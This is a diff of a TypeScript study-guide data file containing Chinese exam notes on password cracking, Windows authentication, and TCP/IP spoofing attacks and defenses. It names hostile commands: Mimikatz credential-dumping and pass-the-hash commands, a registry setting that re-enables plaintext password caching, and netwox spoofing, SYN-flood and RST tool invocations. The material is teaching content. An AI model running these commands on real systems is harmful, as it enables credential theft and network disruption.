+      '课件量化对比：7 位纯数字空间仅 $$10^7$$；若混用数字（10）+ 小写（26）+ 大写（26）+ 特殊符号（32）共 94 字符，7 位口令跃升至 $$(10+26+26+32)^7 = 94^7 \\approx 6.48 \\times 10^{13}$$（课件近似记 $$6 \\times 10^{13}$$）。',
     ],
     formula: '$$N = C^L \\quad \\Longrightarrow \\quad 10^7 \\text{ vs } (10+26+26+32)^7 \\approx 6 \\times 10^{13}$$',
     examTip:
@@ -199,61 +198,62 @@ export const KNOWLEDGE_POINTS_PART2: KnowledgePoint[] = [
     id: 'kp36',
     module: 'm7',
     level: '辨析',
-    title: '口令攻击方法分类、适用场景、彩虹表原理与常用工具',
+    title: '口令攻击方法分类、彩虹表（H/R 链时空权衡）与常用工具',
     summary:
-      '口令攻击总体划分为“主动猜解攻击”与“被动截获攻击”两大阵营，不同方法在在线/离线约束、时间空间开销和适用目标上各有侧重。',
+      '口令攻击划分为“主动猜解”与“被动截获”两大阵营；彩虹表通过预计算哈希-归约交替链实现“以空间换时间”，极速离线破解未加盐哈希。',
     details: [
-      '主动口令攻击：① **字典攻击**——加载包含常见词、生日或社工线索的纯文本字典逐条尝试（工具：`pydictor` 生成定制/社工字典、`L0phtCrack`）；② **强力（暴力）与组合攻击**——穷举字符空间或按规则组合字母数字，适合短口令、无登录锁定限制的离线场景（如用 `ARCHPR` 破解加密压缩包）；③ **彩虹表攻击**——以空间换时间，查阅预计算好的“明文-哈希”链式压缩映射表，极速离线破解**未加盐**的 LM/NTLM/MD5 哈希（工具：`Ophcrack`、`RainbowCrack` `.rt` 支持 CUDA、`Free Rainbow Tables` `.rti` 支持分布式）。',
-      '被动截获攻击：① **欺骗/钓鱼攻击**——伪装网站、客户端或端口重定向套取口令；② **网络嗅探攻击**——在通信路径上用 `Wireshark` 抓包截获 HTTP/FTP/Telnet 等明文凭证；③ **键盘记录**——软硬件记录终端按键输入。',
-      '其他 Windows 经典口令审计工具：`NTSweep`、`NTCrack`、`PWDump`（提取哈希）以及内存提取利器 `Mimikatz`。',
+      '主动口令攻击：① **字典攻击**（`pydictor` 生成定制/社工字典、`L0phtCrack`）；② **强力/组合攻击**（穷举字符空间，如 `ARCHPR` 破离线加密压缩包）；③ **彩虹表攻击**（交替迭代哈希函数 `H` 与归约函数 `R`，只存链首明文与链尾哈希，查表逆推；工具：`Ophcrack`、`RainbowCrack` `.rt` 支持 CUDA、`Free Rainbow Tables` `.rti` 支持分布式）。',
+      '被动截获攻击：① **欺骗/钓鱼**（Phishing = Fishing & Phone，高仿网站/客户端/端口重定向）；② **网络嗅探**（`Wireshark` 抓 HTTP/FTP/Telnet 明文凭证）；③ **键盘记录**。',
+      '其他 Windows 经典口令工具：`NTSweep`、`NTCrack`、`PWDump`、`Mimikatz`。',
     ],
     examTip:
-      '高频辨析：彩虹表本质是“以空间换时间”的预计算映射表，仅对**未加盐（No Salt）**的哈希有效；一旦引入随机盐值（Salt），通用彩虹表即彻底失效！',
+      '高频辨析：彩虹表本质是“以空间换时间”的预计算链式压缩映射表，仅对**未加盐（No Salt）**的哈希有效；加盐后通用彩虹表即失效！',
   },
   {
     id: 'kp37',
     module: 'm7',
     level: '分析',
-    title: 'Windows LM 与 NTLM 认证协议机制剖析及安全缺陷对比',
+    title: 'Windows LM vs NTLM 哈希生成代码、质询-应答与 Pass-the-Hash',
     summary:
-      'Windows 认证历经 LM、NTLM、NTLMv2 向 Kerberos 演进；LM 存在致命的分段与大小写设计漏洞，NTLM 虽消除分段缺陷但采用 MD4 散列与质询-应答机制。',
+      'LM 存在致命的大小写折叠与 7 字节分段 DES 漏洞；NTLM 升级为 Unicode + MD4 与质询-应答避免散列入网，但攻击者一旦窃得 NTLM 哈希仍可实施 Pass-the-Hash（哈希传递）。',
     details: [
-      'LM（LAN Manager）口令处理四大致命缺陷：① 全部转为大写字母（大幅缩小字符空间、增加碰撞）；② 截断或空字符补齐至 14 字节（超过 14 位直接丢弃）；③ **拆分为两个 7 字节独立分组**，分别作 DES 密钥加密固定 64 位 `"Magic"` 常量再拼为 128 位——**无论口令多长，实际最大破解难度仅 7 字节**；④ 网络认证中 8 字节挑战值明文传递，易被嗅探离线破解。',
-      'NTLM 口令处理与质询-应答（Challenge-Response）流程：口令先转 **Unicode** 编码再做 **MD4 散列**得到 128 位哈希（保留大小写、不截断不分段）。网络认证七步流程：① 本地算口令散列；② 明文发用户名给服务器；③ 服务器发随机数 Challenge；④ 客户端用口令散列加密 Challenge 返回 Response（**口令散列本身不在网络中传输**）；⑤ 服务器把“用户名 + Challenge + Response”三元组发域控；⑥ 域控查 SAM 库取对应散列加密 Challenge；⑦ 比对一致则认证通过。',
+      'LM 四大缺陷：① 全转大写；② 截断/补空至 14 字节；③ **拆成两个 7 字节独立分组**分别作 DES 密钥加密固定 64 位 `"Magic"`（`KGS!@#$%`）常量再拼接，**无论口令多长最大破解长度仅 7 字节**；④ 挑战值明文传递。',
+      'NTLM 改进：原始口令转 **Unicode（UTF-16LE）**后执行 **MD4** 散列得 128 位哈希；网络认证采用质询-应答（Challenge-Response）七步流，**口令散列全程不在网络中传输**。',
+      'Pass-the-Hash（PTH，哈希传递）：因 NTLM 认证直接使用“口令散列”参与加密运算而无需明文，攻击者窃得目标的 NTLM 哈希后，无需耗费时间破解出明文即可直接用该哈希构造有效应答实现横向移动登录（如 Mimikatz `sekurlsa::pth`）。',
     ],
     examTip:
-      '简答与选择必考：LM 为何极不安全？关键答出“全转大写 + 定长 14 字节 + 拆两段 7 字节独立 DES 加密（最大破解长度仅 7 字节）”；NTLM 采用 Unicode + MD4 且散列不在网络传输。',
+      '记住 LM 的 `"Magic"` 常量是 `KGS!@#$%`，最大破解瓶颈仅 7 字节；NTLM 用 UTF-16LE + MD4，散列虽不入网但易受 PTH 攻击！',
   },
   {
     id: 'kp38',
     module: 'm7',
     level: '应用',
-    title: 'Windows SAM 口令存储机制与 Mimikatz WDigest 内存提取',
+    title: 'Windows SAM/Mimikatz WDigest 与 Linux `/etc/shadow` 结构解析',
     summary:
-      'Windows 本地账户哈希集中存于 SAM 数据库中，而早期系统为兼容摘要认证在 `lsass` 进程内存中缓存可逆加密的登录明文，成为 Mimikatz 提取凭证的核心突破口。',
+      'Windows 本地哈希存于 SAM、旧版明文缓存于 `lsass` 的 WDigest；Linux 则将口令与过期策略分离存储在权限 `0640/0000` 的 `/etc/shadow` 九字段文件中。',
     details: [
-      'SAM（Security Account Manager，安全账号管理器）三大存储位置：① 文件路径 `%SystemRoot%\\system32\\config\\SAM`；② 备份路径 `%SystemRoot%\\repair\\SAM._`；③ 注册表项 `HKLM\\SAM`（默认仅 SYSTEM 权限可读）。',
-      'Mimikatz 提取明文原理：为支持 RFC 2069/2617 HTTP 摘要认证，Windows 的 **WDigest SSP** 组件会使用 AES/3DES 加密登录明文并缓存在系统认证进程 **`lsass.exe`** 内存中以便随时解密；安全研究者逆向定位了密文与密钥位置，使 Mimikatz 可在获取管理员权限后直接还原明文口令、NTLM 哈希与 Kerberos 票据（进而实施哈希传递/票据传递）。',
-      'Mimikatz 核心命令与 Win10 防护：管理员启动后依次执行 `privilege::debug`（提升调试权限）与 `sekurlsa::logonPasswords`（读取内存凭据）。**Windows 10 及以上默认关闭 WDigest 明文缓存**（仅当修改注册表 `HKLM\\System\\CurrentControlSet\\Control\\SecurityProviders\\Wdigest` 下 `UseLogonCredential = 1` 时才重新开启）。',
+      'Windows SAM 三大存储位置：`%SystemRoot%\\system32\\config\\SAM`、`%SystemRoot%\\repair\\SAM._`、注册表 `HKLM\\SAM`（仅 SYSTEM 可读）。',
+      'Mimikatz 原理与命令：WDigest SSP 为兼容 RFC 2069/2617 HTTP 摘要认证，在 `lsass.exe` 内存中用 AES/3DES 缓存登录明文；管理员执行 `privilege::debug` → `sekurlsa::logonPasswords` 提取。**Win10 及以上默认关闭**（设 `UseLogonCredential=1` 可开启）。',
+      'Linux `/etc/shadow` 结构：每行 9 个冒号分隔字段（用户名、带算法前缀与随机盐的哈希、上次改密天数、最短期限、最长期限、警告天数、宽限期、失效日期、保留）；常见前缀 `$1$`=MD5、`$2a$`/`$2b$`=bcrypt、`$5$`=SHA-256、**`$6$`=SHA-512**、`$y$`=yescrypt。',
     ],
     examTip:
-      '熟记 Mimikatz 读取的目标进程是 `lsass`，依赖组件是 WDigest，两条核心指令为 `privilege::debug` 与 `sekurlsa::logonPasswords`，Win10 起默认关闭该缓存。',
+      '熟记 Mimikatz 读取进程为 `lsass.exe`，Linux `/etc/shadow` 共 9 字段且 `$6$` 代表 SHA-512 加盐哈希！',
   },
   {
     id: 'kp39',
     module: 'm7',
     level: '应用',
-    title: '口令安全防护策略（加盐/复杂度/历史/周期/锁定）与系统加固',
+    title: '口令安全防护（加盐慢哈希代码对比、Windows 策略与系统加固）',
     summary:
-      '构建健壮的口令防线需兼顾“哈希存储抗离线破解（加盐）”、“强口令复杂度与生命周期策略”以及“账号锁定与系统底层权限加固”。',
+      '现代口令存储必须从裸快速哈希全面升级为“每用户独立随机盐 + 慢哈希/内存硬化算法”（Argon2id/bcrypt/PBKDF2），并配合 Windows 五项本地安全策略与底层加固。',
     details: [
-      '加盐（Salt）机制：为每个用户口令拼接一段随机盐值后再计算哈希（$$H(\\text{Password} \\parallel \\text{Salt})$$），使相同明文口令产生完全不同的哈希值，彻底瓦解预计算的通用彩虹表攻击。',
-      'Windows 本地安全策略五大配置：① **密码长度最小值**（设 0 允许空密码，建议充足长度）；② **密码必须符合复杂性要求**（长度 ≥ 6 字符；须包含 **5 类字符中的至少 3 类**：大写 A–Z、小写 a–z、数字 0–9、非字母数字如 `!$#%`、Unicode 字符；且**不得包含用户名中连续 3 个及以上字符**）；③ **强制密码历史**（限制重用旧密码前须使用的新密码个数）；④ **密码最长/最短使用期限**（最长 0–999 天，设 0 永不过期；最短期限配合密码历史防止用户连续快改绕回原密码）；⑤ **账户锁定策略**（防在线高频爆破，但需权衡防 DoS 恶意锁号）。',
-      '系统级防口令猜测加固：硬盘分区采用支持精细 ACL 的 **NTFS** 格式、正确管理默认账户、禁用不必要服务、关闭闲置端口、禁止建立匿名空连接。',
+      '加盐（Salt）与慢哈希：$$H(\\text{Password} \\parallel \\text{Salt})$$ 使同密不同哈希彻底瓦解彩虹表；同时采用高计算/内存开销的慢哈希算法（**PBKDF2 / bcrypt / scrypt / Argon2id**），压制现代 GPU 每秒百亿次暴力穷举。',
+      'Windows 本地安全策略五大配置：① 密码长度最小值（禁设 0 空密）；② 密码必须符合复杂性要求（**≥ 6 字符、5 类中至少 3 类、不含用户名连续 ≥ 3 字符**）；③ 强制密码历史；④ 最长（0–999 天）/最短使用期限（防快速连改绕回旧密）；⑤ 账户锁定策略。',
+      '系统级防口令猜测加固：分区采用 **NTFS**、管理默认账户、禁用不必要服务、关闭闲置端口、禁止建立匿名空连接。',
     ],
-    formula: '$$h = H(\\text{Password} \\parallel \\text{Salt})$$',
+    formula: '$$h = H(\\text{Password} \\parallel \\text{Salt}) \\quad ; \\quad \\text{推荐：PBKDF2 / bcrypt / Argon2id}$$',
     examTip:
-      '高频细节：Windows 密码复杂性规则是“长度 ≥ 6 + 5 类中至少 3 类 + 不含用户名连续 ≥ 3 字符”；密码最短使用期限的作用是配合强制密码历史防止用户刷回数次改回旧密码！',
+      '高频细节：Windows 密码复杂性是“长度 ≥ 6 + 5 类取 3 类 + 不含用户名连续 ≥ 3 字符”；密码最短使用期限配合强制密码历史防绕回旧密码！',
   },
 
   // ==================== 第8章：假消息与协议栈攻击 (m8) ====================
@@ -261,80 +261,79 @@ export const KNOWLEDGE_POINTS_PART2: KnowledgePoint[] = [
     id: 'kp40',
     module: 'm8',
     level: '理解',
-    title: 'TCP/IP 协议栈安全缺陷、四大攻击模式与中间人攻击（MITM）',
+    title: 'TCP/IP 协议栈安全缺陷、四大攻击模式、MITM 与报文构造工具',
     summary:
-      '早期 TCP/IP 协议设计优先考虑互联互通而非内生安全，各层普遍缺乏加密与强身份认证，催生了四大基本攻击模式及组合形态——中间人攻击（MITM）。',
+      '早期 TCP/IP 协议优先追求互联互通而缺乏认证与加密，衍生出被动截获、篡改、中断、伪造四大模式及融合三者的中间人攻击（MITM）。',
     details: [
-      '四大基本网络攻击模式：① **被动截获**（嗅探/监听，破机密性）；② **篡改**（Tampering，破完整性）；③ **中断**（DoS，破可用性）；④ **伪造**（Spoofing，破真实性）。',
-      '中间人攻击（MITM）：攻击者 Mallory 分别与通信双方 Alice、Bob 建立独立会话并双向转发，同时综合实施**截获、篡改与双方身份伪造**；广义 MITM 思想同样体现于第六章函数 Hook 与“象棋小白同时约战两位大师”经典隐喻。',
-      '协议栈各层先天缺陷：接口层（以太网共享明文/无 MAC 认证、PPP 明文）；互联层（IPv4 无源 IP 验证、IP 分片重组漏洞、ICMP 重定向无认证、ARP 广播无验证、BGP 弱认证）；传输层（TCP 半连接队列瓶颈、TCP 会话弱认证）；应用层（DNS 弱验证、SMB NTLM 缺陷、HTTP 明文）。',
-      '原始报文伪造工具：Raw Socket（原始套接字）、C 语言 `Libnet`、Python `Scapy` 以及多功能工具箱 **`Netwox`**（`41` IP 源欺骗、`76` SYN Flood、`78` TCP RST）。',
+      '四大基本模式：被动截获（嗅探/监听，破机密性）、篡改（Tampering，破完整性）、中断（DoS，破可用性）、伪造（Spoofing，破真实性）。',
+      '中间人攻击（MITM）：Mallory 分别与 Alice、Bob 建独立会话双向转发，同时实施截获、篡改与双方欺骗；课程以“象棋小白约战两位大师”、第六章函数 Hook 及 1994 年米特尼克拦截克利夫特 Hicom 电邮 0day 报告为例。',
+      '报文构造与欺骗工具链：Raw Socket、C 语言 **`Libnet`**、Python **`Scapy`**、以及多功能工具箱 **`Netwox`**（`41` IP/ICMP 欺骗、`76` SYN Flood、`78` TCP RST、`86` ICMP 重定向）。',
     ],
     examTip:
-      '牢记 `Netwox` 三大高频工具号：`41` = 伪造 IP/ICMP 包、`76` = TCP SYN Flood、`78` = TCP RST 重置连接！',
+      '牢记 `Netwox` 四大高频工具号：`41` = 伪造 IP/ICMP 包、`76` = SYN Flood、`78` = TCP RST、`86` = ICMP 路由重定向！',
   },
   {
     id: 'kp41',
     module: 'm8',
     level: '分析',
-    title: 'IP 源地址欺骗原理、On-Path / Off-Path 盲攻击条件与防护',
+    title: 'IP 源地址欺骗（On-Path/Off-Path 盲攻条件）、`netwox 41` 与诱饵扫描',
     summary:
-      '由于 IP 路由器转发仅依据目的 IP 而绝不核验源 IP 真实性，攻击者可任意伪造源 IP；在无法嗅探回包的 Off-Path 场景下，必须通过 DoS 压制与 ISN 猜测实施盲攻击。',
+      '由于路由器转发仅参考目的 IP 而绝不核验源 IP 真实性，攻击者可任意伪造源 IP；在 Off-Path 盲攻场景下必须同时实施 DoS 压制与 ISN 序列号预测。',
     details: [
-      '核心原理：路由器转发机制仅查目的 IP 路由表，不对源 IP 做真实性校验（类似现实世界不核验寄件人的平信）。',
-      '两种欺骗模式与生效条件：① **On-Path Spoofing（路径上）**：攻击者位于通信链路（网关、ARP 欺骗/重定向劫持或恶意路由器），能直接嗅探回包完成交互；② **Off-Path Spoofing（盲攻击，如 1994 年米特尼克攻陷下村勉主机）**：收不到目标 C 发给受信任主机 B 的 `SYN+ACK`，必须同时满足两个苛刻条件——**先对受信任主机 B 实施 DoS 使其失能**（防止 B 收到意外 `SYN+ACK` 后回复 `RST` 中断连接），且能采样并成功**猜测目标服务器 C 的 TCP 初始序列号（ISN）**以伪造最终 `ACK = ISN + 1`。',
-      '典型应用场景：DoS 与反射放大攻击（无需回包且隐藏源头，如 Smurf/UDP 反射）、隐蔽混淆扫描（`nmap -D` 诱饵扫描）、绕过基于 IP 的主机信任关系（早期 Unix r-services 免密登录）。',
-      '四大防范措施：① **随机化 TCP ISN**（彻底阻断远程盲猜）；② 摒弃基于 IP 地址的信任认证，改用加密身份认证；③ 采用 **IPsec / HTTPS** 加密传输；④ 路由器与网关启用**入站/出站源地址过滤（Ingress / Egress Filtering）**。',
+      '核心原理：类似早期平信不核验寄件人，路由器仅按目的 IP 查表转发而不验证源 IP。',
+      '两种欺骗模式：① **On-Path**（位于网关或经 ARP/ICMP 劫持，可直接嗅探回包）；② **Off-Path 盲攻击**（1985 Robert Morris 提出，1994 米特尼克攻陷下村勉主机）：须满足① **先对受信任主机 B 发动 DoS**（防 B 回 `RST` 毁连接）；② 采样并成功**猜测目标服务器 C 的 ISN** 盲发 `ACK = 猜测 ISN + 1`。下村勉最终靠 `tcpdump` 日志异常与人工排查破案。',
+      '应用场景与工具：DoS/反射放大、`nmap -D` 诱饵混淆扫描（“法不责众”）、绕过 IP 信任（r-services）；`netwox 41` 伪造 ICMP 源地址报文。',
+      '四大防护措施：① **随机化 ISN**；② 摒弃基于 IP 的信任策略；③ **IPsec/HTTPS** 加密；④ 路由器启用**入站/出站过滤（Ingress / Egress Filtering）**。',
     ],
     examTip:
-      '大题高频：Off-Path IP 欺骗盲攻击为何必须先对受信任主机 B 发动 DoS？答：若 B 正常运行，收到服务器 C 发来的非预期 `SYN+ACK` 时会自动回复 `RST` 直接撕毁攻击者正在伪造的连接！',
+      '大题高频：Off-Path IP 欺骗盲攻击为何必须先对受信任主机 B 发动 DoS？答：若 B 正常运行，收到服务器 C 的非预期 `SYN+ACK` 会自动回发 `RST` 撕毁伪造连接！',
   },
   {
     id: 'kp42',
     module: 'm8',
     level: '分析',
-    title: 'ARP 协议机制、三种 ARP 欺骗方式与局域网防护',
+    title: 'ARP 协议机制（RFC 826）、三种欺骗方式与 Scapy 演示',
     summary:
-      'ARP 协议负责局域网内 IP 到 MAC 的地址解析，因其广播问询无身份校验且主机动态缓存会盲目接受未请求的主动应答，成为内网嗅探与 MITM 劫持的首选跳板。',
+      'ARP 协议负责局域网内 IP 到 MAC 的解析，因广播问询无身份认证且动态缓存允许主动未请求刷写，成为交换网嗅探与 MITM 劫持的首选跳板。',
     details: [
-      'ARP 机制与安全缺陷（RFC 826）：请求（Opcode `0x1`）广播发送，应答（Opcode `0x2`）单播回复，核心字段含 SHA/SPA（发送方 MAC/IP）与 THA/TPA（目标 MAC/IP）。为提升效率，主机维护动态 ARP 缓存（`arp -a` 查看、`arp -s` 静态添加），且**允许在未发送请求的情况下直接被收到的 ARP 应答刷新缓存**，缺乏任何认证机制。',
-      '三种 ARP 欺骗方式：① **抢答 ARP 查询**（监听到广播请求后抢在真主机前回复伪造 MAC）；② **主动投毒应答**（无需请求，周期性向目标发送伪造 ARP Reply 覆写其缓存）；③ **网关 ARP 欺骗（双向投毒 MITM）**（向受害主机谎称自己是网关，同时向网关谎称自己是受害主机，并开启攻击机 IP 转发，使全双向流量流经攻击机）。',
-      '危害与防范：引发局域网断网、内网明文嗅探、MITM 会话劫持与网页挂马；防范措施包括关键节点**静态绑定 IP-MAC（`arp -s IP MAC`）**、部署 ARP 防火墙与交换机 DAI 检测、划分 VLAN 缩小广播域，以及全链路采用加密传输协议。',
+      'ARP 报文结构（RFC 826，1982）：硬件类型 `0x1`（以太网）、协议类型 `0x0800`（IPv4）、操作码 **Request `0x1` / Reply `0x2`**，核心四元组 SHA（发送方 MAC）、SPA（发送方 IP）、THA（目标 MAC）、TPA（目标 IP）。',
+      '三种欺骗方式（课件“黄蓉交作业”三场景）：① **抢答查询**（监听广播请求后抢答假 MAC）；② **主动投毒应答**（无请求主动发伪造 Reply 覆写缓存）；③ **网关 ARP 欺骗（双向投毒 MITM）**（双向伪装主机与网关并**开启攻击机 IP 转发**防止断网）。',
+      '危害与防护：内网嗅探、TCP 会话劫持、ARP 病毒与挂马；防御用**静态绑定 `arp -s IP MAC`**、ARP 防火墙/交换机 DAI、VLAN 分段及上层 HTTPS/SSH 加密。',
     ],
     examTip:
-      '注意双向网关 ARP 欺骗成功窃听而不致目标断网的关键：攻击机在双向投毒的同时必须开启自身的**数据包路由转发功能**！',
+      '注意双向网关 ARP 欺骗不断网窃听的关键：攻击机双向投毒的同时必须开启自身的**数据包路由转发功能**！',
   },
   {
     id: 'kp43',
     module: 'm8',
     level: '分析',
-    title: 'ICMP 路由重定向攻击原理、流量劫持场景与防御',
+    title: 'ICMP 路由重定向攻击（`netwox 86` 与路由表对比）及防御',
     summary:
-      'ICMP 重定向本用于网关通知同网段主机选择更优下一跳路由，但因报文缺乏身份认证，攻击者可冒充默认网关将受害者的出站路由指向自己实现路径劫持。',
+      'ICMP 重定向缺乏源身份认证，攻击者可冒充默认网关向受害主机注入伪造“应使用的新路由器 IP”报文，在三层篡改其路由表实现路径劫持。',
     details: [
-      '正常机制与漏洞根源：当主机向默认网关发送数据包，而网关发现同子网存在更短路径路由器时，会向主机发 ICMP Redirect 报文更新其路由表；但协议未验证重定向报文是否确由合法网关发出。',
-      '攻击过程与场景：攻击者结合 IP 源地址欺骗冒充默认网关，向受害主机发送伪造 ICMP 路由重定向报文，将“新网关 IP”设为攻击机地址并开启攻击机转发；受害主机更新路由后，发往目标网段的流量即绕行攻击机，进而转为 On-Path 状态实施嗅探、篡改或假冒攻击。',
-      '防御措施：在主机内核与边界网关上**禁用或过滤不可信的 ICMP 路由重定向报文**（如关闭 Linux 接受重定向内核参数），并在传输与应用层启用 IPsec/TLS/HTTPS 加密协议保障即使流量被绕行也不泄密。',
+      '报文格式：包含类型（Type=5）、代码（Code=0–3）、校验和、**应使用的路由器 IP 地址**、以及触发重定向的原始 IP 首部与前 8 字节载荷。',
+      '攻击过程与 `netwox 86`：攻击机冒充合法网关 `172.31.4.1`，向受害机 `172.31.4.200` 发送 ICMP Redirect 将下一跳设为攻击机 `172.31.4.210`，开启攻击机 IP 转发即转为 On-Path 状态（注意若攻击机内核亦发重定向则会告知真网关更快导致“谎言还是真话”回弹现象）。',
+      '防护措施：主机内核与防火墙过滤/禁用不可信的 ICMP 重定向报文、校验是否确来自本地合法网关，并叠加端到端加密协议。',
     ],
     examTip:
-      '对比 ARP 欺骗与 ICMP 重定向：ARP 欺骗篡改数据链路层的 **IP-MAC 缓存表**（二层），ICMP 重定向篡改网络层的**主机路由表**（三层），二者均可将攻击者推入 On-Path MITM 位置。',
+      '对比层级：ARP 欺骗污染二层 **IP-MAC 缓存表**；ICMP 重定向污染三层**主机路由表**（`route print` 可直接观察新增的 `/32` 劫持条目）！',
   },
   {
     id: 'kp44',
     module: 'm8',
     level: '计算',
-    title: 'TCP RST 攻击原理、生效条件（On-Path vs Off-Path）与应用场景',
+    title: 'TCP RST 攻击原理（`netwox 78`）、生效双条件与盲攻复杂度',
     summary:
-      '伪造合法的 TCP RST 报文可瞬间强行掐断正在通信的 TCP 会话，其核心门槛在于精准匹配四元组并使序列号（SEQ）落入接收窗口内。',
+      '伪造合法 TCP RST 报文可瞬间强行掐断通信会话，其核心门槛在于四元组完全匹配且序列号（SEQ）落入接收窗口内。',
     details: [
-      '正常 RST 产生与状态机处理：当未建连主机收到 TCP 包、关闭端口收到 SYN、或收到异常 SEQ/ACK 时发送 RST。接收方核验 SEQ 有效后：若状态为 `LISTEN` 则忽略；若为 `SYN-RECEIVED` 则退回 `LISTEN`；**若为 `ESTABLISHED` 及其他任意状态则直接关闭连接进入 `CLOSE`**。',
-      'TCP RST 攻击生效两条件：① **四元组（源/目的 IP 与端口）完全一致**；② **序列号 `SEQ` 落在当前 TCP 接收窗口内**。',
-      'On-Path vs Off-Path 复杂度对比：**On-Path RST** 可直接监听获取四元组与当前 SEQ，并结合 IP 欺骗向通信双方发 RST 断连（工具：`netwox 78 -i "目标IP"`）；**Off-Path 盲攻**需同时盲猜 32 位 SEQ（$$2^{32}$$，约 40 亿）与 16 位随机源端口（$$2^{16}$$，约 6.5 万），总空间高达 $$2^{48}$$，按 Cisco 研究（62.5 Kpps）耗时约 142 年，实际不可行。',
-      '四大应用场景：恶意拒绝服务（断连）、安全系统主动重置入侵连接、云厂商利用防护设施关闭未备案网站（On-Path）、以及防火墙/GFW 阻断特定会话。',
+      '正常 RST 产生与状态机响应：未建连收包、关闭端口收 SYN、异常 SEQ/ACK 触发。收到有效 SEQ 的 RST 后：`LISTEN` 忽略、**`SYN_RECEIVED` 退回 `LISTEN`**、**`ESTABLISHED` 及其他状态直接进入 `CLOSE`**。',
+      '生效双条件与工具：① **四元组完全一致**；② **`SEQ` 在当前接收窗口内**。On-Path 可嗅探双向发 RST（`netwox 78 -i "172.*.*.188"`）。',
+      'Off-Path 盲攻复杂度：须同时猜 32 位 SEQ（$$2^{32}$$）与 16 位随机源端口（$$2^{16}$$），空间达 $$2^{48}$$；Cisco 学者测算 62.5 Kpps 耗时 **142 年**，实际不可行。',
+      '应用场景：恶意 DoS、重置入侵连接、云厂商关闭未备案站点（On-Path）、防火墙/GFW 阻断。',
     ],
     formula: '$$\\text{Off-Path 空间} = 2^{32}\\text{ (SEQ)} \\times 2^{16}\\text{ (源端口)} = 2^{48}$$',
     examTip:
-      '高频考题：TCP 状态处于 `SYN-RECEIVED` 收到有效 RST 后退回 `LISTEN`，而处于 `ESTABLISHED` 收到有效 RST 直接进入 `CLOSE`；屏蔽未备案网站采用的是 On-Path RST！',
+      '单方面配置客户端忽略 RST 无法抵御 On-Path 攻击，因为攻击者会**同时向客户端和服务器端双向发送伪造 RST**！',
   },
   {
     id: 'kp45',
@@ -342,11 +341,11 @@ export const KNOWLEDGE_POINTS_PART2: KnowledgePoint[] = [
     level: '分析',
     title: 'On-Path DNS 欺骗（竞赛法则）、有状态防火墙与分层安全协议栈',
     summary:
-      'On-Path DNS 欺骗凭借更短的链路延迟在“竞赛法则”中抢先向受害者投递虚假解析结果；从全局视野看，TCP/IP 协议栈安全防御必须依托四层安全协议协同加固。',
+      'On-Path DNS 欺骗借更短链路延迟抢先投递虚假解析结果；TCP/IP 全局加固须依托接口层、网络层、传输层、应用层四层安全协议协同。',
     details: [
-      'On-Path DNS 欺骗原理与特征：攻击者嗅探局域网发出的 DNS UDP 查询，直接拿到全部匹配要素（IP、源端口、16 位 QueryID、查询域名），立即伪造虚假 `域名 → 钓鱼 IP` 响应包抢先发回受害者。依据**竞赛法则**，受害者会先后收到两个应答，**先到达的伪造应答被采纳、后到达的真实应答被直接丢弃**！防御：部署 **DNSSEC**、加密 DNS 传输、提高事务 ID 与源端口随机性。',
-      '有状态防火墙（三次握手代理）防 SYN Flood：代理防火墙截获客户端 SYN 并代服务器完成完整三次握手，维护连接表项的 **NEW / GOOD / BAD** 状态，仅将验证为 GOOD 的合法连接转交给后端真实服务器。',
-      'TCP/IP 四层安全协议栈映射：① **网络接口层**：无线 WPA/WPA2、统一接入认证 802.1X；② **网络互联层**：**IPsec 协议簇**——**AH** 提供完整性、数据源认证与抗重放（不加密），**ESP** 同时提供**机密性**、认证、完整性与抗重放；③ **传输层**：TLS/SSL；④ **应用层**：HTTPS、SSH、SFTP、S/MIME、SET、DNSSEC。此外，**IPv6 取消了 ARP 协议**（由邻居发现协议取代），拥有超大地址空间抑制扫描并原生增强加密支持，但欺骗威胁并未彻底消失。',
+      'On-Path DNS 欺骗：嗅探查询直接获取 IP、源端口、QueryID 与域名，毫秒级抢发虚假应答；依**竞赛法则**先到的伪造包被采纳、后到的真应答被丢弃（Off-Path Kaminsky 缓存投毒与 SSL 剥离详见 `kp56`）。',
+      '有状态防火墙（三次握手代理）：代后端服务器完成三次握手，维护 **NEW / GOOD / BAD** 连接状态表，仅把 GOOD 合法会话转发给后端。',
+      '分层安全协议栈：接口层 **WPA/WPA2、802.1X**；网络层 **IPsec**（**AH** 完整性/认证/抗重放不加密；**ESP** 额外提供**机密性**）；传输层 **TLS/SSL**；应用层 **HTTPS/SSH/SFTP/S/MIME/SET/DNSSEC**。**IPv6 取消了 ARP**，大地址空间抑制扫描并原生增强加密，但欺骗威胁并未彻底消失。',
     ],
     examTip:
       '必考对比：IPsec 中 AH **不提供机密性**，ESP **提供机密性 + 完整性 + 认证 + 抗重放**；IPv6 中已没有 ARP 协议！',
@@ -357,16 +356,16 @@ export const KNOWLEDGE_POINTS_PART2: KnowledgePoint[] = [
     id: 'kp46',
     module: 'm9',
     level: '理解',
-    title: 'IEEE 802 无线标准体系、802.11 架构（CSMA/CA）与接入流程',
+    title: 'IEEE 802 无线标准体系、802.11 架构（CSMA/CA）与卫星通信',
     summary:
-      '802.11（WiFi）定义了无线局域网的物理层与 MAC 层规范，因无线介质无法边发边听碰撞而采用 CSMA/CA 机制，终端接入须历经四个标准阶段。',
+      '802.11（WiFi）定义了无线局域网物理层与 MAC 层规范，因无线介质无法边发边听碰撞而采用 CSMA/CA，终端接入历经四个标准步骤。',
     details: [
-      'IEEE 802 无线标准阵营：**802.11**（WLAN / WiFi，覆盖约 100m）、**802.15**（WPAN 无线个域网，如 802.15.1 蓝牙 Bluetooth、802.15.3 UWB、802.15.4 ZigBee）、**802.16**（WMAN / WiMax 无线城域网）；卫星通信则涵盖卫星电话（铱星/天通一号）、导航定位（北斗/GPS）与宽带卫星互联网。',
-      '802.11 核心基础：MAC 层访问控制采用带冲突避免的载波侦听多路访问 **CSMA/CA**（区别于有线以太网 CSMA/CD）；两种工作模式为 **Infrastructure**（基础架构模式，经 AP 转发）与 **Ad hoc**（点对点自组网）；两大标识为 **SSID**（WiFi 网络名称）与 **BSSID**（无线接入点 AP 的 MAC 地址）。',
-      '802.11 终端联网四步流程：① **信道扫描**（主动 Probe 或被动监听 Beacon 发现网络）→ ② **认证（Authentication）**（按加密协议校验身份口令）→ ③ **关联（Association）**（AP 同意接入并建立链路）→ ④ **DHCP**（动态分配 IP 地址实现上层通信）。',
